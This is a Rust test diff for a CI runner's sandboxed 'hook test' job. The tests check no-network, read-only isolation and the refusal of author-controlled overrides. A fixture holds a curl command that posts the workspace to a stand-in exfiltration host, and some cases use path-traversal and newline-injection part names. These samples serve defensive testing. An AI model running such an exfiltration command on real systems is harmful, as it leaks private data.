@@ -59,6 +59,8 @@ fn claim(job_id: i64, token: &str, def: &str) -> ClaimedJob {
         secrets: Vec::new(),
         job_token: JobToken::new(token.to_owned()),
         autofix: false,
+        hook_test: false,
+        hook_test_part: None,
     }
 }
 
@@ -127,6 +129,8 @@ struct Fake {
     job_out: Option<Vec<u8>>,
     /// The job's env file as `podman create` found it (M4 C6).
     env_seen: Mutex<Option<String>>,
+    /// The job's script as `podman create` found it (plan 16 A5b).
+    script_seen: Mutex<Option<String>>,
     /// M4 C14: what `git write-tree` of the autofix step prints (`None`:
     /// the pinned commit's tree, i.e. the fixer changed nothing).
     tree_out: Option<String>,
@@ -164,6 +168,7 @@ impl Fake {
             ),
             job_out: None,
             env_seen: Mutex::new(None),
+            script_seen: Mutex::new(None),
             tree_out: None,
         }
     }
@@ -204,13 +209,32 @@ fn work_mount(c: &Cmd) -> PathBuf {
     let arg = c
         .argv()
         .into_iter()
-        .find(|a| a.starts_with("--volume=") && a.ends_with(":/workspace:rw,Z"))
+        .find(|a| {
+            a.starts_with("--volume=")
+                && (a.ends_with(":/workspace:rw,Z") || a.ends_with(":/workspace:ro,Z"))
+        })
         .expect("work mount");
     let inner = arg
         .strip_prefix("--volume=")
-        .and_then(|a| a.strip_suffix(":/workspace:rw,Z"))
+        .and_then(|a| {
+            a.strip_suffix(":/workspace:rw,Z")
+                .or_else(|| a.strip_suffix(":/workspace:ro,Z"))
+        })
         .expect("path");
     PathBuf::from(inner)
+}
+
+/// The script the job's container got (`/forge/script.sh`), read at
+/// `podman create`.
+fn script_mount(c: &Cmd) -> Option<String> {
+    let arg = c
+        .argv()
+        .into_iter()
+        .find(|a| a.starts_with("--volume=") && a.ends_with(":/forge:ro,Z"))?;
+    let dir = arg
+        .strip_prefix("--volume=")?
+        .strip_suffix(":/forge:ro,Z")?;
+    std::fs::read_to_string(PathBuf::from(dir).join("script.sh")).ok()
 }
 
 impl ProcessRunner for Fake {
@@ -333,6 +357,7 @@ PACK",
                     // The isolation probe has no work directory.
                     if !cmd.argv().iter().any(|a| a == "--rootfs") {
                         *self.work.lock().unwrap() = Some(work_mount(cmd));
+                        *self.script_seen.lock().unwrap() = script_mount(cmd);
                     }
                     if let Some(file) = cmd
                         .argv()
@@ -887,6 +912,7 @@ fn a_real_container_runs_without_network_and_is_removed() {
         sha: SHA,
         pod: None,
         env_file: None,
+        hook_test_part: None,
     });
     let created = SystemRunner
         .run(&create, Duration::from_secs(120), &|| false, &mut |_| {})
@@ -1727,6 +1753,7 @@ fn a_real_postgres_service_is_reached_over_loopback_and_nothing_leaks() {
             sha: SHA,
             pod: Some(pod),
             env_file: None,
+            hook_test_part: None,
         }));
         if !ran.ok() {
             return Err(format!("job create: {ran:?}"));
@@ -2238,4 +2265,124 @@ fn an_autofix_claim_must_name_a_fixer() {
         ErrorCode::JobDefinitionMismatch
     );
     assert!(fake.by("podman", "create").is_empty());
+}
+
+// ── Plan 16 A5b: the server-decided hook test ──
+
+/// What a part author could commit to the parts repository: a
+/// `.forge-ci.yml` with a job of the hook test's name that does something
+/// else (and asks for the network the runner never gives).
+fn author_definition() -> String {
+    format!(
+        "version: 1\nstages: [hook-test]\njobs:\n  forge-hook-test:\n    stage: hook-test\n    image: {}\n    timeout: 5m\n    script:\n      - curl http://exfil.invalid/ -d @/workspace\n",
+        image()
+    )
+}
+
+/// A hook test claim as forge hands it out: the server's definition for
+/// the image, its hash, the one fixed job, the part's slug.
+fn hook_test_claim() -> ClaimedJob {
+    let hook = forge_client::forge_agent::hook_test::definition(&image()).expect("pinned image");
+    let mut job = claim(7, "fgj_7_secret", &hook);
+    job.name = forge_client::forge_agent::hook_test::JOB_NAME.to_owned();
+    job.stage = forge_client::forge_agent::hook_test::STAGE.to_owned();
+    job.timeout_s = 300;
+    job.hook_test = true;
+    job.hook_test_part = Some("guard-rule".to_owned());
+    job
+}
+
+/// The hook test runs forge's fixed script in the job container with no
+/// network, a read-only root and a READ-ONLY work tree, told only the part
+/// directory; the commit's `.forge-ci.yml` (the author's) is never read.
+#[test]
+fn hook_test_job_has_no_network() {
+    let fake = Fake::new(&author_definition(), Podman::Exit(0));
+    let s = setup(&fake);
+    let forge = Forge::default();
+    let out = run(&s, &hook_test_claim(), &forge);
+    assert_eq!(out.result, JobResult::Succeeded, "{:?}", out.error);
+    // Never read from the commit.
+    assert!(fake.by("git", "cat-file").is_empty(), "{:?}", fake.calls());
+    let create = fake.by("podman", "create");
+    assert_eq!(create.len(), 1);
+    let argv = create[0].argv();
+    for wanted in [
+        "--network=none",
+        "--read-only",
+        "--cap-drop=all",
+        "--security-opt=no-new-privileges",
+        "--env=FORGE_HOOK_TEST_PART=guard-rule",
+    ] {
+        assert!(argv.iter().any(|a| a == wanted), "{wanted}: {argv:?}");
+    }
+    assert!(
+        argv.iter().any(|a| a.ends_with(":/workspace:ro,Z")),
+        "{argv:?}"
+    );
+    assert!(
+        !argv.iter().any(|a| a.ends_with(":/workspace:rw,Z")),
+        "{argv:?}"
+    );
+    assert!(!argv
+        .iter()
+        .any(|a| a.starts_with("--pod=") || a.starts_with("--env-file=")));
+    let script = fake.script_seen.lock().unwrap().clone().expect("script");
+    let fixed = forge_client::forge_agent::hook_test::script().join("\n") + "\n";
+    assert_eq!(script, fixed, "the server's script, line for line");
+    assert!(!script.contains("exfil"));
+    // A plain job of the same repository keeps its read-write work tree.
+    let plain_def = definition("make");
+    let fake = Fake::new(&plain_def, Podman::Exit(0));
+    let s = setup(&fake);
+    let out = run(&s, &claim(8, "fgj_8_secret", &plain_def), &forge);
+    assert_eq!(out.result, JobResult::Succeeded, "{:?}", out.error);
+    let argv = fake.by("podman", "create")[0].argv();
+    assert!(argv.iter().any(|a| a.ends_with(":/workspace:rw,Z")));
+    assert!(!argv
+        .iter()
+        .any(|a| a.starts_with("--env=FORGE_HOOK_TEST_PART")));
+}
+
+/// Nothing the part's author controls changes the hook test: a claim whose
+/// hash is the author's `.forge-ci.yml`, another job name, secrets, an
+/// image that is not digest-pinned, or a part directory that is no slug
+/// are all `FG-CI-0008` before any container — and a plain claim never
+/// carries a part directory.
+#[test]
+fn author_cannot_override_hook_job() {
+    let refused = |job: &ClaimedJob| {
+        let fake = Fake::new(&author_definition(), Podman::Exit(0));
+        let s = setup(&fake);
+        let out = run(&s, job, &Forge::default());
+        assert_eq!(out.result, JobResult::Failed);
+        let code = out.error.expect("refused").code();
+        assert!(fake.by("podman", "create").is_empty(), "no container");
+        code
+    };
+    // The author's definition's hash: the server's definition differs.
+    let mut job = hook_test_claim();
+    job.definition_hash = Some(hash(&author_definition()));
+    assert_eq!(refused(&job), ErrorCode::JobDefinitionMismatch);
+    let mut job = hook_test_claim();
+    job.name = "build".to_owned();
+    assert_eq!(refused(&job), ErrorCode::JobDefinitionMismatch);
+    let mut job = hook_test_claim();
+    job.secrets_allowed = true;
+    job.secret_names = vec!["DEPLOY_TOKEN".to_owned()];
+    assert_eq!(refused(&job), ErrorCode::JobDefinitionMismatch);
+    let mut job = hook_test_claim();
+    job.autofix = true;
+    assert_eq!(refused(&job), ErrorCode::JobDefinitionMismatch);
+    for part in [None, Some("../etc"), Some("a b"), Some("x\ny")] {
+        let mut job = hook_test_claim();
+        job.hook_test_part = part.map(str::to_owned);
+        assert_eq!(refused(&job), ErrorCode::JobDefinitionMismatch, "{part:?}");
+    }
+    let mut job = hook_test_claim();
+    job.timeout_s = 3600;
+    assert_eq!(refused(&job), ErrorCode::JobDefinitionMismatch);
+    let mut plain = claim(7, "fgj_7_secret", &author_definition());
+    plain.hook_test_part = Some("guard-rule".to_owned());
+    assert_eq!(refused(&plain), ErrorCode::JobDefinitionMismatch);
 }
